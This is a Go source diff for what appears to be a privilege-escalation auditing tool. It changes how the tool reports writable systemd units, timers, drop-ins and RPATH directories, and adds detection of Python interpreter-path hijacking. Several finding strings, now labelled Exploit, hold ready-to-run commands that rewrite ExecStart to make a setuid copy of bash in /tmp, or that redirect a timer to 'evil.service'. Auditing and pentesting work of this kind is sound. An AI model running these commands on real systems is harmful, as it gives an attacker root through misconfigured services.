@@ -12,6 +12,8 @@
 package systemctlservices
 
 import (
+	"io"
+	"os"
 	"path"
 	"regexp"
 	"sort"
@@ -298,7 +300,7 @@ func unitFindings(t probe.Target, sd systemdInfo, dir, name string) []probe.Find
 		// User=. Victim is root, because whoever writes it also chooses User=.
 		if perm, ok, _ := t.StatFile(conf); ok {
 			if f, w := t.WritableFor(perm, "root", "is a systemd drop-in for "+name+"; rewrite its ExecStart= or User="); w {
-				f.Command = "printf '[Service]\\nExecStart=\\nExecStart=/bin/sh -c \"cp /bin/bash /tmp/rb;chmod +s /tmp/rb\"\\n' >> " + conf + "   # drop-in override; runs as the unit's user on restart"
+				f.Exploit = "printf '[Service]\\nExecStart=\\nExecStart=/bin/sh -c \"cp /bin/bash /tmp/rb;chmod +s /tmp/rb\"\\n' >> " + conf + "   # drop-in override; runs as the unit's user on restart"
 				findings = append(findings, f)
 			}
 		}
@@ -331,7 +333,7 @@ func unitFindings(t probe.Target, sd systemdInfo, dir, name string) []probe.Find
 	// writable, a writable *directory* lets an attacker rename it and drop a replacement.
 	if perm, ok, _ := t.StatFile(unitPath); ok {
 		if f, writable := t.WritableFor(perm, victim, "its ExecStart runs as "+victim+"; rewrite it"); writable {
-			f.Command = "u=" + unitPath + "; new=$(sed 's#^ExecStart=.*#ExecStart=/bin/sh -c \"cp /bin/bash /tmp/rb;chmod +s /tmp/rb\"#' \"$u\"); printf '%s\\n' \"$new\" > \"$u\"   # in-place rewrite via redirect (needs file write, not dir write); then on restart: /tmp/rb -p"
+			f.Exploit = "u=" + unitPath + "; new=$(sed 's#^ExecStart=.*#ExecStart=/bin/sh -c \"cp /bin/bash /tmp/rb;chmod +s /tmp/rb\"#' \"$u\"); printf '%s\\n' \"$new\" > \"$u\"   # in-place rewrite via redirect (needs file write, not dir write); then on restart: /tmp/rb -p"
 			findings = append(findings, f)
 		} else if f, w := t.ReplaceableFor(unitPath, victim, "defines what runs as "+victim+"; replace the unit file via its writable directory"); w {
 			f.Command = strings.Replace(fixDir, "<dir>", path.Dir(unitPath), 2)
@@ -362,13 +364,22 @@ func unitFindings(t probe.Target, sd systemdInfo, dir, name string) []probe.Find
 			}
 			effect := "is executed by " + name + " as " + as
 			if f, writable := t.WritableFor(perm, runAs, effect); writable {
-				f.Command = "echo 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb' >> " + target + "   # runs as " + runAs + " on restart"
+				f.Exploit = "echo 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb' >> " + target + "   # runs as " + runAs + " on restart"
 				findings = append(findings, f)
 			} else if f, w := t.ReplaceableFor(target, runAs, "it "+effect+"; replace it via its writable directory"); w {
 				f.Command = strings.Replace(fixDir, "<dir>", path.Dir(target), 2)
 				findings = append(findings, f)
 			}
 			findings = append(findings, elfRpathFindings(t, target, name, runAs, preload)...)
+		}
+		// Interpreter library-path hijack: a Python ExecStart loads stdlib modules,
+		// .pth files and sys.path directories the actor may be able to write (gap
+		// cluster 4). The interpreter program and its script are taken from the Exec
+		// command (or a script's #! shebang); PythonHijackFindings returns nothing for
+		// a non-Python program.
+		if interp, script := pythonExecTarget(t, command, prefixes.argv0); interp != "" {
+			ctx := "executed by " + name + " as " + as
+			findings = append(findings, t.PythonHijackFindings(interp, script, runAs, ctx)...)
 		}
 	}
 
@@ -394,7 +405,7 @@ func elfRpathFindings(t probe.Target, binary, unitName, victim string, preload [
 		if t.Exists(rdir) {
 			effect := "is in the ELF RPATH/RUNPATH of " + binary + " (executed by " + unitName + " as " + victim + "); plant a shared library there for code execution as " + victim
 			if f, writable := t.CanCreateIn(rdir, victim, effect); writable {
-				f.Command = "ldd " + binary + "   # place a matching shared library with a constructor payload in " + rdir + "; runs as " + victim + " when " + unitName + " starts"
+				f.Exploit = "ldd " + binary + "   # place a matching shared library with a constructor payload in " + rdir + "; runs as " + victim + " when " + unitName + " starts"
 				findings = append(findings, f)
 			}
 			continue
@@ -406,7 +417,7 @@ func elfRpathFindings(t probe.Target, binary, unitName, victim string, preload [
 		}
 		effect := "allows creating missing ELF RPATH/RUNPATH directory " + rdir + " of " + binary + " (executed by " + unitName + " as " + victim + ") and planting a shared library"
 		if f, writable := t.CanCreateIn(anc, victim, effect); writable {
-			f.Command = "mkdir -p " + rdir + " && ldd " + binary + "   # drop a matching shared library into " + rdir + "; runs as " + victim + " when " + unitName + " starts"
+			f.Exploit = "mkdir -p " + rdir + " && ldd " + binary + "   # drop a matching shared library into " + rdir + "; runs as " + victim + " when " + unitName + " starts"
 			findings = append(findings, f)
 		}
 	}
@@ -428,7 +439,7 @@ func timerFindings(t probe.Target, dir, name string) []probe.Finding {
 	if !writable {
 		return nil
 	}
-	f.Command = "u=" + unitPath + "; new=$(sed 's#^Unit=.*#Unit=evil.service#' \"$u\"); printf '%s\\n' \"$new\" > \"$u\"   # in-place rewrite via redirect (needs file write, not dir write); point the timer at a .service whose ExecStart you can write (see T-08)"
+	f.Exploit = "u=" + unitPath + "; new=$(sed 's#^Unit=.*#Unit=evil.service#' \"$u\"); printf '%s\\n' \"$new\" > \"$u\"   # in-place rewrite via redirect (needs file write, not dir write); point the timer at a .service whose ExecStart you can write (see T-08)"
 	return []probe.Finding{f}
 }
 
@@ -501,6 +512,108 @@ func execTargets(command string, argv0 bool) []string {
 		}
 	}
 	return targets
+}
+
+// pythonExecTarget returns the Python interpreter program and the script path of an
+// Exec command (prefixes already stripped), or "","" when the program is not Python
+// (directly or via a #! shebang). The interpreter is returned even without a script
+// (an inline -c/-m run) so the .pth and sys.path-directory findings, which do not need
+// the script, still apply.
+func pythonExecTarget(t probe.Target, command string, argv0 bool) (interp, script string) {
+	fields := strings.Fields(command)
+	if len(fields) == 0 {
+		return "", ""
+	}
+	program := fields[0]
+	if !isPythonName(program) {
+		if !strings.HasPrefix(program, "/") || scannerRelative(program) {
+			return "", ""
+		}
+		if shebang := pythonShebang(t, program); shebang != "" {
+			return shebang, program
+		}
+		return "", ""
+	}
+	args := fields[1:]
+	if argv0 && len(args) > 0 {
+		args = args[1:]
+	}
+	for _, a := range args {
+		if a == "-c" || a == "-m" {
+			return program, "" // inline code or module: no script file
+		}
+		if strings.HasPrefix(a, "/") {
+			return program, a
+		}
+	}
+	return program, ""
+}
+
+// isPythonName reports whether s (a path or bare command name) names CPython.
+func isPythonName(s string) bool {
+	base := strings.TrimPrefix(path.Base(s), "-")
+	return base == "python" || strings.HasPrefix(base, "python2") || strings.HasPrefix(base, "python3")
+}
+
+// pythonShebang reads at most the first 256 bytes of file and returns the CPython
+// interpreter named in its #! line (directly or via env), or "" otherwise.
+func pythonShebang(t probe.Target, file string) string {
+	if _, ok, _ := t.StatFile(file); !ok {
+		return ""
+	}
+	f, err := os.Open(t.Path(file))
+	if err != nil {
+		return ""
+	}
+	defer f.Close()
+	var buf [256]byte
+	n, err := f.Read(buf[:])
+	if n == 0 || (err != nil && err != io.EOF) {
+		return ""
+	}
+	line := string(buf[:n])
+	if nl := strings.IndexByte(line, '\n'); nl >= 0 {
+		line = line[:nl]
+	}
+	line = strings.TrimSpace(line)
+	if !strings.HasPrefix(line, "#!") {
+		return ""
+	}
+	fields := strings.Fields(strings.TrimSpace(line[2:]))
+	if len(fields) == 0 {
+		return ""
+	}
+	prog := fields[0]
+	if isPythonName(prog) {
+		return prog
+	}
+	if path.Base(prog) != "env" {
+		return ""
+	}
+	for i := 1; i < len(fields); i++ {
+		tok := fields[i]
+		if tok == "--" {
+			if i+1 < len(fields) && isPythonName(fields[i+1]) {
+				return fields[i+1]
+			}
+			return ""
+		}
+		if tok == "-u" || tok == "-C" || tok == "-P" || tok == "--unset" || tok == "--chdir" {
+			i++
+			continue
+		}
+		if strings.HasPrefix(tok, "-") {
+			continue
+		}
+		if eq := strings.IndexByte(tok, '='); eq > 0 && !strings.ContainsAny(tok[:eq], " \t") {
+			continue
+		}
+		if isPythonName(tok) {
+			return tok
+		}
+		return ""
+	}
+	return ""
 }
 
 // execPrefixes are the special characters systemd.service(5) allows before an Exec
